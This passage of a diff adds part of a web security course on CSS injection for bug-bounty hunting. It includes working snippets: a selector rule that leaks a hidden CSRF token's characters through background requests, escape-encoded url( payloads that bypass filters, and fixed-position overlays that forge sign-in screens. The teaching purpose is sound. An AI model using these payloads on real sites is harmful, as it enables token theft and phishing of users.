+      <tr><td><code>content</code> on <code>::before</code>/<code>::after</code></td><td><code>a::after{content:url(//c/x)}</code></td><td>the element is drawn</td></tr>
+      <tr><td><code>image-set()</code></td><td><code>background:image-set("//c/x" 1x)</code></td><td>same, and it takes a plain string (no <code>url(</code>)</td></tr>
+      <tr><td><code>@font-face</code></td><td><code>@font-face{font-family:f;src:url(//c/x)}</code></td><td>drawn text actually uses that font</td></tr>
+      <tr><td><code>@import</code></td><td><code>@import url(//c/x.css);</code></td><td>always, immediately</td></tr>
+    </tbody>
+  </table></div>
+  <p><b>"Drawn" is the key word.</b> Elements with <code>display:none</code> (and hidden inputs) are not drawn, so their background never loads. <code>visibility:hidden</code> and <code>opacity:0</code> elements <em>are</em> still drawn (just invisible), so their requests do fire.</p>
+
+  <h3>Family 2: properties that move and cover things</h3>
+  <dl class="words">
+    <dt>position</dt><dd><code>static</code> (normal flow), <code>relative</code>, <code>absolute</code> (placed inside its container), <code>fixed</code> (pinned to the <b>window</b>).</dd>
+    <dt>inset / top / left</dt><dd>Where to place it. <code>inset:0</code> means top, right, bottom and left are all 0, so it fills the space.</dd>
+    <dt>width / height</dt><dd><code>100vw</code> / <code>100vh</code> = the full window width / height.</dd>
+    <dt>z-index</dt><dd>Stacking order. A higher number is drawn on top.</dd>
+    <dt>opacity</dt><dd><code>0</code> = invisible but still there and still clickable.</dd>
+    <dt>pointer-events</dt><dd><code>none</code> = clicks pass through to whatever is underneath.</dd>
+    <dt>display</dt><dd><code>none</code> removes the element from the drawing entirely.</dd>
+  </dl>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 266" role="img" aria-label="Side by side: with position absolute the attacker's box stays inside the email pane; with position fixed it covers the whole webmail window">
+    <text class="t sans b" x="10" y="20">position: absolute  (what the filter allows)</text>
+    <text class="t sans b" x="400" y="20">position: fixed  (the bypass)</text>
+    <rect class="bx" x="10" y="30" width="370" height="200" rx="6"/>
+    <rect class="gr" x="10" y="30" width="370" height="18"/>
+    <rect class="bg" x="10" y="48" width="86" height="182"/>
+    <text class="m sans s11" x="22" y="70">Inbox</text><text class="m sans s11" x="22" y="90">Sent</text><text class="m sans s11" x="22" y="110">Drafts</text>
+    <rect class="bx" x="106" y="58" width="264" height="162" rx="3"/>
+    <text class="m sans s11" x="116" y="74">email body</text>
+    <rect class="atk" x="118" y="84" width="240" height="124" rx="3"/>
+    <text class="rt sans b" x="238" y="142" text-anchor="middle">attacker's box</text>
+    <text class="rt sans s11" x="238" y="160" text-anchor="middle">stays inside the email</text>
+    <rect class="bx" x="400" y="30" width="370" height="200" rx="6"/>
+    <rect class="gr" x="400" y="30" width="370" height="18"/>
+    <rect class="bg" x="400" y="48" width="86" height="182"/>
+    <text class="m sans s11" x="412" y="70">Inbox</text>
+    <rect class="bx" x="496" y="58" width="264" height="162" rx="3"/>
+    <rect class="atk" x="400" y="48" width="370" height="182"/>
+    <text class="rt sans b s15" x="585" y="126" text-anchor="middle">Session expired</text>
+    <text class="rt sans" x="585" y="148" text-anchor="middle">Sign in again →</text>
+    <text class="rt sans s11" x="585" y="172" text-anchor="middle">(covers the whole window)</text>
+    <text class="m sans" x="195" y="254" text-anchor="middle">pinned to its container</text>
+    <text class="m sans" x="585" y="254" text-anchor="middle">pinned to the window, on top of everything</text>
+  </svg></div>
+  <figcaption><b>The one-word difference behind a whole bug class.</b> Webmail sanitizers often turn <code>fixed</code> into <code>absolute</code> so an email can't escape its pane. Getting <code>fixed</code> through means the email can draw a fake sign-in screen over the real interface (Roundcube <a href="https://hackerone.com/reports/3590586">#3590586</a>, Module 11).</figcaption></figure>
+
+  <h3>Family 3: properties that change what text says</h3>
+  <p><code>font-size:0</code> or <code>color:transparent</code> hide real text. <code>::before{content:"fake text"}</code> draws new text. Together they forge what a user reads (Module 16).</p>
+
+  <h3>Family 4: variables (custom properties)</h3>
+  <p>Any property starting with <code>--</code> is a variable you invent: <code>--a: url(//c/a)</code>. Read it back with <code>var(--a)</code>, and give a fallback with <code>var(--a, none)</code>. Attackers use variables to collect several leaked values into one property (Module 05 shows why).</p>
+</section>
+
+<!-- ============================================================ F5 -->
+<section class="mod" id="f5">
+  <span class="eyebrow">#id &gt; .class &gt; tag · later wins · !important wins</span>
+  <h2><span class="num">05</span>Who wins: the cascade</h2>
+  <p class="goal">When two rules set the same property on the same element, only one value is used. Knowing which explains two attacker problems: lost leaks and overlays that don't show.</p>
+
+  <p>The browser decides in this order (simplified):</p>
+  <ol>
+    <li><b><code>!important</code></b> beats normal declarations.</li>
+    <li>A <b><code>style=""</code> attribute</b> beats stylesheet rules (unless those are <code>!important</code>).</li>
+    <li>A <b>more specific selector</b> wins: <code>#id</code> beats <code>.class</code>, which beats <code>tag</code>. More parts beat fewer.</li>
+    <li>With a tie, the <b>later</b> rule wins.</li>
+  </ol>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 236" role="img" aria-label="Two matching rules writing the same background property produce only one request; writing to two different variables and layering them produces two requests">
+    <defs>
+      <marker id="m5" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m5g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#9AA0A8"/></marker>
+    </defs>
+    <text class="t sans b" x="10" y="16">Problem: two rules, one property</text>
+    <rect class="bx" x="10" y="28" width="272" height="30" rx="4"/><text class="rt" x="20" y="48">#p[data-x^="a"]{background:url(/a)}</text>
+    <rect class="bx" x="10" y="68" width="272" height="30" rx="4"/><text class="rt" x="20" y="88">#p[data-x$="z"]{background:url(/z)}</text>
+    <line class="lnl dash" x1="282" y1="43" x2="338" y2="56" marker-end="url(#m5g)"/>
+    <text class="m sans s11" x="300" y="38">loses</text>
+    <line class="ln" x1="282" y1="83" x2="338" y2="70" marker-end="url(#m5)"/>
+    <rect class="gr" x="340" y="46" width="150" height="34" rx="4"/><text class="t b" x="415" y="67" text-anchor="middle">background</text>
+    <text class="m sans s11" x="415" y="98" text-anchor="middle">one slot per element</text>
+    <line class="ln" x1="490" y1="63" x2="546" y2="63" marker-end="url(#m5)"/>
+    <rect class="bx" x="548" y="46" width="222" height="34" rx="4"/><text class="t" x="659" y="67" text-anchor="middle">1 request: /z only</text>
+    <text class="t sans b" x="10" y="140">Fix: separate variables, one layered background</text>
+    <rect class="bx" x="10" y="152" width="272" height="30" rx="4"/><text class="rt" x="20" y="172">#p[data-x^="a"]{--a:url(/a)}</text>
+    <rect class="bx" x="10" y="192" width="272" height="30" rx="4"/><text class="rt" x="20" y="212">#p[data-x$="z"]{--b:url(/z)}</text>
+    <line class="ln" x1="282" y1="167" x2="308" y2="167" marker-end="url(#m5)"/>
+    <line class="ln" x1="282" y1="207" x2="308" y2="207" marker-end="url(#m5)"/>
+    <rect class="gr" x="310" y="152" width="60" height="30" rx="4"/><text class="t" x="340" y="172" text-anchor="middle">--a</text>
+    <rect class="gr" x="310" y="192" width="60" height="30" rx="4"/><text class="t" x="340" y="212" text-anchor="middle">--b</text>
+    <line class="ln" x1="370" y1="167" x2="408" y2="181" marker-end="url(#m5)"/>
+    <line class="ln" x1="370" y1="207" x2="408" y2="194" marker-end="url(#m5)"/>
+    <rect class="bx" x="410" y="170" width="240" height="34" rx="4"/><text class="t" x="530" y="191" text-anchor="middle">background: var(--a), var(--b)</text>
+    <line class="ln" x1="650" y1="187" x2="678" y2="187" marker-end="url(#m5)"/>
+    <rect class="bx" x="680" y="170" width="90" height="34" rx="4"/><text class="t" x="725" y="191" text-anchor="middle">2 requests</text>
+  </svg></div>
+  <figcaption><b>Why leaks go missing, and the fix.</b> When both rules match the same element, the cascade keeps one <code>background</code> and drops the other, so you lose a leak without noticing. Writing each match into its own variable and listing them all in one multi-layer <code>background</code> keeps every request.</figcaption></figure>
+
+  <p><b>The second problem is overlays that don't show.</b> The site's own CSS may set <code>position</code> or <code>z-index</code> with higher priority than yours. That's why overlay payloads often carry <code>!important</code>.</p>
+</section>
+
+<!-- ============================================================ F6 -->
+<section class="mod" id="f6">
+  <span class="eyebrow">style="" · &lt;style&gt; · &lt;link&gt; · @import</span>
+  <h2><span class="num">06</span>Where CSS lives, and how far it reaches</h2>
+  <p class="goal">The same CSS has very different power depending on where your input lands. This is the first thing to identify on any finding.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 820 220" role="img" aria-label="Three places CSS lives: a style attribute reaches one element; a style block reaches any element through selectors; an external sheet reaches any element and can keep talking to the attacker's server">
+    <defs>
+      <rect id="cell6" width="30" height="24" rx="3"/>
+      <marker id="m6" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <text class="t sans b" x="10" y="22">style="…" attribute</text>
+    <text class="t sans b" x="250" y="22">&lt;style&gt; block</text>
+    <text class="t sans b" x="490" y="22">external sheet / @import</text>
+    <rect class="bg" x="10" y="34" width="220" height="130" rx="6"/>
+    <rect class="bg" x="250" y="34" width="220" height="130" rx="6"/>
+    <rect class="bg" x="490" y="34" width="220" height="130" rx="6"/>
+    <use href="#cell6" class="bx" x="26" y="50"/><use href="#cell6" class="bx" x="64" y="50"/><use href="#cell6" class="bx" x="102" y="50"/><use href="#cell6" class="bx" x="140" y="50"/><use href="#cell6" class="bx" x="178" y="50"/>
+    <use href="#cell6" class="bx" x="26" y="86"/><use href="#cell6" class="bx" x="64" y="86"/><use href="#cell6" class="atk" x="102" y="86"/><use href="#cell6" class="bx" x="140" y="86"/><use href="#cell6" class="bx" x="178" y="86"/>
+    <use href="#cell6" class="bx" x="26" y="122"/><use href="#cell6" class="bx" x="64" y="122"/><use href="#cell6" class="bx" x="102" y="122"/><use href="#cell6" class="bx" x="140" y="122"/><use href="#cell6" class="bx" x="178" y="122"/>
+    <use href="#cell6" class="bx" x="266" y="50"/><use href="#cell6" class="atk" x="304" y="50"/><use href="#cell6" class="bx" x="342" y="50"/><use href="#cell6" class="bx" x="380" y="50"/><use href="#cell6" class="bx" x="418" y="50"/>
+    <use href="#cell6" class="bx" x="266" y="86"/><use href="#cell6" class="bx" x="304" y="86"/><use href="#cell6" class="bx" x="342" y="86"/><use href="#cell6" class="atk" x="380" y="86"/><use href="#cell6" class="bx" x="418" y="86"/>
+    <use href="#cell6" class="atk" x="266" y="122"/><use href="#cell6" class="bx" x="304" y="122"/><use href="#cell6" class="bx" x="342" y="122"/><use href="#cell6" class="bx" x="380" y="122"/><use href="#cell6" class="atk" x="418" y="122"/>
+    <use href="#cell6" class="bx" x="506" y="50"/><use href="#cell6" class="atk" x="544" y="50"/><use href="#cell6" class="bx" x="582" y="50"/><use href="#cell6" class="bx" x="620" y="50"/><use href="#cell6" class="bx" x="658" y="50"/>
+    <use href="#cell6" class="bx" x="506" y="86"/><use href="#cell6" class="bx" x="544" y="86"/><use href="#cell6" class="bx" x="582" y="86"/><use href="#cell6" class="atk" x="620" y="86"/><use href="#cell6" class="bx" x="658" y="86"/>
+    <use href="#cell6" class="atk" x="506" y="122"/><use href="#cell6" class="bx" x="544" y="122"/><use href="#cell6" class="bx" x="582" y="122"/><use href="#cell6" class="bx" x="620" y="122"/><use href="#cell6" class="atk" x="658" y="122"/>
+    <rect class="atk" x="736" y="72" width="76" height="46" rx="4"/>
+    <text class="rt sans" x="774" y="92" text-anchor="middle">your</text><text class="rt sans" x="774" y="108" text-anchor="middle">server</text>
+    <line class="atkline" x1="712" y1="86" x2="734" y2="86" marker-end="url(#m6)"/>
+    <line class="atkline" x1="734" y1="104" x2="714" y2="104" marker-end="url(#m6)"/>
+    <text class="t sans" x="120" y="186" text-anchor="middle">one element only</text>
+    <text class="t sans" x="360" y="186" text-anchor="middle">any element, via selectors</text>
+    <text class="t sans" x="600" y="186" text-anchor="middle">any element + a live server</text>
+    <text class="m s11" x="120" y="206" text-anchor="middle">CSP: style-src-attr</text>
+    <text class="m s11" x="360" y="206" text-anchor="middle">CSP: style-src-elem</text>
+    <text class="m s11" x="600" y="206" text-anchor="middle">CSP: style-src-elem (host)</text>
+  </svg></div>
+  <figcaption><b>Reach grows left to right.</b> Each square is an element on the page; red squares are ones your CSS can style. An external stylesheet can also hold a conversation with your server while the page loads, which is what makes whole-token theft possible (Module 13). The bottom line names the CSP rule that can block each one (Module 17).</figcaption></figure>
+
+  <h3>The trap: the HTML parser runs first</h3>
+  <p>Your input passes through <b>two parsers</b>: first HTML, then CSS. How the HTML parser treats it depends on where it lands, and the difference decides whether a quote breaks out.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 196" role="img" aria-label="The same input &amp;quot; is decoded to a real quote inside a style attribute, which can end a CSS string, but stays as literal text inside a style element">
+    <defs>
+      <marker id="m7" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m7r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <text class="m sans s11" x="70" y="76" text-anchor="middle">your input</text>
+    <rect class="atk" x="10" y="82" width="120" height="40" rx="4"/>
+    <text class="rt b s13" x="70" y="107" text-anchor="middle">&amp;quot;</text>
+    <line class="ln" x1="130" y1="94" x2="168" y2="58" marker-end="url(#m7)"/>
+    <line class="ln" x1="130" y1="110" x2="168" y2="150" marker-end="url(#m7)"/>
+    <rect class="bx" x="170" y="30" width="150" height="44" rx="4"/>
+    <text class="t sans" x="245" y="48" text-anchor="middle">inside style="…"</text><text class="m sans s11" x="245" y="64" text-anchor="middle">an HTML attribute</text>
+    <line class="ln" x1="320" y1="52" x2="338" y2="52" marker-end="url(#m7)"/>
+    <rect class="bx" x="340" y="30" width="190" height="44" rx="4"/>
+    <text class="t sans" x="435" y="48" text-anchor="middle">HTML parser decodes</text><text class="t" x="435" y="64" text-anchor="middle">&amp;quot; → "</text>
+    <line class="ln" x1="530" y1="52" x2="548" y2="52" marker-end="url(#m7)"/>
+    <rect class="bx" x="550" y="30" width="100" height="44" rx="4"/>
+    <text class="t sans" x="600" y="48" text-anchor="middle">CSS sees</text><text class="t b" x="600" y="64" text-anchor="middle">"</text>
+    <line class="atkline" x1="650" y1="52" x2="668" y2="52" marker-end="url(#m7r)"/>
+    <rect class="atk" x="670" y="30" width="100" height="44" rx="4"/>
+    <text class="rt sans b" x="720" y="48" text-anchor="middle">string ends</text><text class="rt sans s11" x="720" y="64" text-anchor="middle">breakout</text>
+    <rect class="bx" x="170" y="132" width="150" height="44" rx="4"/>
+    <text class="t sans" x="245" y="150" text-anchor="middle">inside &lt;style&gt;</text><text class="m sans s11" x="245" y="166" text-anchor="middle">a raw-text element</text>
+    <line class="ln" x1="320" y1="154" x2="338" y2="154" marker-end="url(#m7)"/>
+    <rect class="bx" x="340" y="132" width="190" height="44" rx="4"/>
+    <text class="t sans" x="435" y="150" text-anchor="middle">no decoding at all</text><text class="t" x="435" y="166" text-anchor="middle">&amp;quot; stays &amp;quot;</text>
+    <line class="ln" x1="530" y1="154" x2="548" y2="154" marker-end="url(#m7)"/>
+    <rect class="bx" x="550" y="132" width="100" height="44" rx="4"/>
+    <text class="t sans" x="600" y="150" text-anchor="middle">CSS sees</text><text class="t" x="600" y="166" text-anchor="middle">&amp;quot;</text>
+    <line class="ln" x1="650" y1="154" x2="668" y2="154" marker-end="url(#m7)"/>
+    <rect class="gr" x="670" y="132" width="100" height="44" rx="4"/>
+    <text class="t sans" x="720" y="150" text-anchor="middle">just text</text><text class="m sans s11" x="720" y="166" text-anchor="middle">no breakout</text>
+  </svg></div>
+  <figcaption><b>"Escaped for HTML" is not "escaped for CSS".</b> A developer who HTML-encodes a value before putting it in a <code>style</code> attribute has protected the HTML, not the CSS: the browser decodes it straight back. Real CVEs: MISP (tag colour), Hono (JSX style objects), Snipe-IT (encoding reversed).</figcaption></figure>
+</section>
+
+<!-- ============================================================ F7 -->
+<section class="mod" id="f7">
+  <span class="eyebrow">F12 → Elements → Styles · Computed · Network</span>
+  <h2><span class="num">07</span>Your toolkit &amp; playground</h2>
+  <p class="goal">Three tools are enough: DevTools to see what the browser accepted, a request logger to see what left the page, and a local playground page to practise on.</p>
+
+  <dl class="words">
+    <dt>Elements → Styles</dt><dd>Every rule that applies to the selected element. A crossed-out declaration lost the cascade; a yellow ⚠ means the browser rejected it.</dd>
+    <dt>Elements → Computed</dt><dd>The final value the browser actually uses. <b>This is your proof that CSS was accepted</b>: seeing it in the page source proves nothing.</dd>
+    <dt>Network</dt><dd>Every request the page made. A CSS leak shows up here as an image or font request.</dd>
+    <dt>Console</dt><dd>CSP errors appear here ("Refused to load…"), which tells you what the policy blocked.</dd>
+    <dt>a request logger</dt><dd>Something that prints every request it receives. Locally: <code>python3 -m http.server 8000</code>. On real targets: Burp Collaborator or interactsh.</dd>
+  </dl>
+
+  <div class="lab"><div class="hd">Playground<span>30 min · run it yourself</span></div>
+    <ol>
+      <li>Make a folder and save this as <code>~/learning/css-injection/play.html</code>:
+        <div class="code"><span class="cap">play.html</span><pre>&lt;!doctype html&gt;
+&lt;form&gt;
+  &lt;input type="hidden" name="csrf" value="9f3a1c"&gt;
+  &lt;div id="box" style="background:lightblue"&gt;I am the email box&lt;/div&gt;
+  &lt;button&gt;Save&lt;/button&gt;
+&lt;/form&gt;
+&lt;p&gt;I am the webmail interface&lt;/p&gt;
+&lt;style&gt;
+  /* you will write rules here */
+&lt;/style&gt;</pre></div></li>
+      <li>In a second terminal, in the same folder: <code>python3 -m http.server 8000</code>. Leave it open. This is your request logger.</li>
+      <li>Open <code>http://127.0.0.1:8000/play.html</code> (use your port if you picked another). Press <kbd>F12</kbd>, tick <b>Network → Disable cache</b>, then go to Elements and double-click the <code>style</code> attribute of <code>#box</code>. Steps 4–6 are live DevTools edits: no reload needed, and a reload undoes them.</li>
+      <li>Add <code>position:fixed;top:0;left:0;width:100%;height:100%;z-index:99999</code>. The box now covers the page (Module 04).</li>
+      <li>Add <code>banana:yellow;</code> and check the Computed tab: it's ignored and everything else still applies. That's the forgiving parser (Module 09).</li>
+      <li>Change <code>fixed</code> to <code>fixed !important</code>. It still covers the page: you've reproduced what got through Roundcube.</li>
+      <li>Open <code>play.html</code> in your <b>text editor</b> (not DevTools: DevTools edits vanish on reload). Replace the comment inside <code>&lt;style&gt;</code> with <code>input[name=csrf][value^="9"] ~ button{background:url(/leak-9)}</code>, <b>save</b>, then reload. The server terminal should show <code>GET /leak-9</code> (a 404, which is fine). If reloads only show <code>304</code> and no <code>/leak-9</code>, the file wasn't saved. Change <code>"9"</code> to <code>"8"</code>, save, reload, and confirm nothing arrives.</li>
+      <li>In the file again, change the rule to target the hidden input itself (<code>input[name=csrf][value^="9"]{background:url(/leak-self)}</code>). Does a request arrive? Explain why (Module 04, "drawn").</li>
+    </ol>
+  </div>
+  <p>If you finish step 8 and can explain every result, you know enough CSS for Part II.</p>
+</section>
+
+<div class="partband" id="part2"><b>Part II · The attack</b><span>From a primitive to a paid finding.</span></div>
+
+<!-- ============================================================ 08 -->
+<section class="mod" id="a1">
+  <span class="eyebrow">:root { --primitive: css; --paid-for: impact; }</span>
+  <h2><span class="num">08</span>What it pays, and why</h2>
+  <p class="goal">CSS injection means your input is parsed as CSS in someone else's browser. On its own that is a <em>primitive</em>. Programs pay for what it reaches.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 262" role="img" aria-label="A ladder of five outcomes, from a restyle that pays little to a chain to account takeover that pays most">
+    <rect class="gr" x="10" y="176" width="146" height="64" rx="4"/>
+    <text class="t sans s11" x="83" y="194" text-anchor="middle">restyle or</text>
+    <text class="t sans s11" x="83" y="210" text-anchor="middle">'phishing' screenshot</text>
+    <text class="t sans b" x="83" y="230" text-anchor="middle">Low · $0–250</text>
+    <rect class="gr" x="164" y="146" width="146" height="94" rx="4"/>
+    <text class="t sans s11" x="237" y="164" text-anchor="middle">request past a</text>
+    <text class="t sans s11" x="237" y="180" text-anchor="middle">protection (beacon)</text>
+    <text class="t sans b" x="237" y="200" text-anchor="middle">Low–Med</text>
+    <text class="m sans s11" x="237" y="216" text-anchor="middle">often $0 (eligibility)</text>
+    <rect class="bx" x="318" y="116" width="146" height="124" rx="4"/>
+    <text class="t sans s11" x="391" y="134" text-anchor="middle">forged display</text>
+    <text class="t sans s11" x="391" y="150" text-anchor="middle">someone acts on</text>
+    <text class="t sans b" x="391" y="170" text-anchor="middle">Low–High</text>
+    <text class="m sans s11" x="391" y="186" text-anchor="middle">e.g. $900</text>
+    <rect class="bx" x="472" y="86" width="146" height="154" rx="4"/>
+    <text class="t sans s11" x="545" y="104" text-anchor="middle">secret leaves</text>
+    <text class="t sans s11" x="545" y="120" text-anchor="middle">the page</text>
+    <text class="t sans b" x="545" y="140" text-anchor="middle">Medium–High</text>
+    <rect class="atk" x="626" y="56" width="146" height="184" rx="4"/>
+    <text class="rt sans s11" x="699" y="74" text-anchor="middle">chain to account</text>
+    <text class="rt sans s11" x="699" y="90" text-anchor="middle">takeover</text>
+    <text class="rt sans b" x="699" y="110" text-anchor="middle">High</text>
+    <text class="rt sans s11" x="699" y="126" text-anchor="middle">$4.8k–8.7k</text>
+    <text class="m sans s11" x="10" y="258">stops at the primitive</text>
+    <text class="m sans s11" x="772" y="258" text-anchor="end">completes a chain</text>
+  </svg></div>
+  <figcaption><b>The payout ladder</b> (schematic, not to scale). Bands come from the disclosed reports in the table below. Each rung up requires demonstrating something the rung below doesn't.</figcaption></figure>
+
+  <div class="tbl"><table>
+    <thead><tr><th>What the report demonstrated</th><th>Real examples</th><th>Outcome</th></tr></thead>
+    <tbody>
+      <tr><td>Restyle or a "phishing" screenshot</td><td>Grammarly <a href="https://hackerone.com/reports/500436">#500436</a> (Medium→Low, $250 shown on page); Clario <a href="https://hackerone.com/reports/783993">#783993</a> (Medium→Low); Shopify <a href="https://hackerone.com/reports/601192">#601192</a> ($0, ineligible type); <a href="https://medium.com/@dsonbacker/a-250-css-injection-my-first-finding-on-hackerone-8863ad253560">dsonbacker</a> ($250)</td><td class="num-col">Low · $0–250</td></tr>
+      <tr><td>A request leaves despite a protection</td><td>Nextcloud/Roundcube <a href="https://hackerone.com/reports/3443563">#3443563</a>, <a href="https://hackerone.com/reports/3590583">#3590583</a> (Medium, $0, asset ineligible)</td><td class="num-col">Low–Medium</td></tr>
+      <tr><td>A forged display someone acts on</td><td>Shopify packing slip <a href="https://hackerone.com/reports/1087122">#1087122</a> (Low, $900 on page); Rocket.Chat <a href="https://hackerone.com/reports/1401268">#1401268</a> (raised to High, OSS $0); Monero <a href="https://hackerone.com/reports/3679471">#3679471</a> (Medium)</td><td class="num-col">Low–High</td></tr>
+      <tr><td>A secret leaves the page</td><td>Acronis <a href="https://hackerone.com/reports/1245165">#1245165</a> (High→Medium, "paid like reflected XSS"); Slack <a href="https://hackerone.com/reports/679969">#679969</a> (Low→Medium, $500 per a third-party scrape)</td><td class="num-col">Medium–High</td></tr>
+      <tr><td>The leak or click completes an account takeover</td><td>GitLab <a href="https://hackerone.com/reports/1533976">#1533976</a> (High 7.7, $8,690 per corpus); <a href="https://blog.voorivex.team/css-data-exfiltration-to-steal-oauth-token">Voorivex</a> OAuth-token theft (2 × $4,850, per the blog)</td><td class="num-col">High</td></tr>
+    </tbody>
+  </table></div>
+
+  <p>Platform defaults agree. Bugcrowd's VRT has no CSS entry; the nearest bucket is <em>HTML Content Injection</em> at <b>P5</b>. Intigriti defaults content, HTML and CSS injection to <b>Low</b> unless critical confidential data is stolen. Google VRP treats content spoofing alone as not a vulnerability.</p>
+
+  <div class="rule"><p><b>The thesis of this course.</b> CSS injection pays when it reaches one of four outcomes: <b>(1)</b> a secret leaves the page, <b>(2)</b> a click becomes a state change, <b>(3)</b> a trust-critical display is forged for another user, or <b>(4)</b> it escalates to JavaScript. Everything in Part II feeds one of these. A finding that reaches none of them is a P5.</p></div>
+</section>
+
+<!-- ============================================================ 09 -->
+<section class="mod" id="a2">
+  <span class="eyebrow">u\72l( == url(</span>
+  <h2><span class="num">09</span>Grammar for attackers</h2>
+  <p class="goal">Six parser facts explain almost every breakout and filter bypass you'll meet. Each one is a place where a filter and the browser disagree.</p>
+
+  <h3>1. The parser forgives, so injection survives garbage</h3>
+  <p>When CSS hits something it can't parse, it drops just that declaration or rule and resumes at the next <code>;</code> or <code>}</code>. In <code>body{color:red; banana:yellow; background:blue}</code> only <code>banana</code> is lost. For an attacker, the site's leftover text after your payload costs you one declaration, never the whole sheet. Module 11 shows this in a real breakout.</p>
+
+  <h3>2. Escapes spell keywords, so string filters miss them</h3>
+  <p>A backslash plus 1–6 hex digits is one character, written as its code point (<code>u</code> = 75, <code>r</code> = 72, <code>l</code> = 6C). Escapes are valid inside identifiers, so the browser rebuilds the word. One optional space after an escape is swallowed. You need it when the next letter is also a hex digit: <code>fix\65 d</code> = <code>fixed</code>, but <code>fix\65d</code> would be a different character.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 190" role="img" aria-label="The text u backslash 72 l open-paren is not the string url( to a filter, but the browser decodes backslash 72 to r and reads url(, so the request fires">
+    <defs>
+      <marker id="m10" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m10r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <text class="m sans" x="10" y="52">you write</text>
+    <text class="m sans" x="10" y="140">browser reads</text>
+    <rect class="atk" x="130" y="30" width="36" height="34" rx="4"/><text class="rt s13" x="148" y="52" text-anchor="middle">u</text>
+    <rect class="atk" x="172" y="30" width="56" height="34" rx="4"/><text class="rt s13" x="200" y="52" text-anchor="middle">\72</text>
+    <rect class="atk" x="234" y="30" width="36" height="34" rx="4"/><text class="rt s13" x="252" y="52" text-anchor="middle">l</text>
+    <rect class="atk" x="276" y="30" width="36" height="34" rx="4"/><text class="rt s13" x="294" y="52" text-anchor="middle">(</text>
+    <line class="ln" x1="148" y1="64" x2="148" y2="116" marker-end="url(#m10)"/>
+    <line class="ln" x1="200" y1="64" x2="200" y2="116" marker-end="url(#m10)"/>
+    <line class="ln" x1="252" y1="64" x2="252" y2="116" marker-end="url(#m10)"/>
+    <line class="ln" x1="294" y1="64" x2="294" y2="116" marker-end="url(#m10)"/>
+    <rect class="bx" x="130" y="118" width="36" height="34" rx="4"/><text class="t s13" x="148" y="140" text-anchor="middle">u</text>
+    <rect class="bx" x="172" y="118" width="56" height="34" rx="4"/><text class="t s13 b" x="200" y="140" text-anchor="middle">r</text>
+    <rect class="bx" x="234" y="118" width="36" height="34" rx="4"/><text class="t s13" x="252" y="140" text-anchor="middle">l</text>
+    <rect class="bx" x="276" y="118" width="36" height="34" rx="4"/><text class="t s13" x="294" y="140" text-anchor="middle">(</text>
+    <text class="m sans s11" x="200" y="174" text-anchor="middle">\72 is hex for "r"</text>
+    <line class="ln" x1="312" y1="47" x2="360" y2="47" marker-end="url(#m10)"/>
+    <rect class="gr" x="362" y="30" width="290" height="34" rx="4"/><text class="t sans" x="507" y="52" text-anchor="middle">filter searches for "url(" → not found</text>
+    <line class="ln" x1="652" y1="47" x2="680" y2="47" marker-end="url(#m10)"/>
+    <rect class="gr" x="682" y="30" width="88" height="34" rx="4"/><text class="t sans" x="726" y="52" text-anchor="middle">passes</text>
+    <line class="ln" x1="312" y1="135" x2="360" y2="135" marker-end="url(#m10)"/>
+    <rect class="bx" x="362" y="118" width="90" height="34" rx="4"/><text class="t b s13" x="407" y="140" text-anchor="middle">url(</text>
+    <line class="atkline" x1="452" y1="135" x2="500" y2="135" marker-end="url(#m10r)"/>
+    <rect class="atk" x="502" y="118" width="150" height="34" rx="4"/><text class="rt sans b" x="577" y="140" text-anchor="middle">request fires</text>
+  </svg></div>
+  <figcaption><b>Two readers, two answers.</b> The filter compares raw text; the browser decodes first. Roundcube's remote-content filter (CVE-2026-114728) was bypassed exactly this way.</figcaption></figure>
+
+  <div class="code"><span class="cap">all of these load the image</span><pre>background:url(//c.example/x)
+background:URL(//c.example/x)
+background:u\72l(//c.example/x)
+background:\75 rl(//c.example/x)
+background:\000075rl(//c.example/x)</pre></div>
+
+  <h3>3. Comments sit between tokens only</h3>
+  <p><code>u/**/rl(</code> is <b>not</b> <code>url(</code> in a modern browser: the comment splits it into two pieces. That was an old IE trick; never claim it. The reverse catches sanitizers: inside an <em>unquoted</em> <code>url(...)</code>, <code>/*</code> is just part of the URL, not a comment (Roundcube CVE-2026-26079 was comment handling).</p>
+
+  <h3>4. <code>!important</code> allows whitespace</h3>
+  <p><code>fixed !important</code>, <code>fixed!important</code> and <code>fixed ! important</code> are all legal. Any check that compares the whole value as one string breaks. Module 11 walks through the Roundcube bug that did exactly this.</p>
+
+  <h3>5. <code>@import</code> must come first</h3>
+  <p><code>@import</code> is only valid before every other rule (except <code>@charset</code> and <code>@layer</code> statements), and it is ignored inside <code>@media{}</code>. If your input lands in the middle of a sheet you can't import, so use a one-sheet technique (Module 13).</p>
+
+  <h3>6. Where CSS enters decides what it can reach</h3>
+  <p>Covered in Module 06. Before writing any payload, name your surface: style attribute, <code>&lt;style&gt;</code> block, or stylesheet URL.</p>
+
+  <div class="qa">
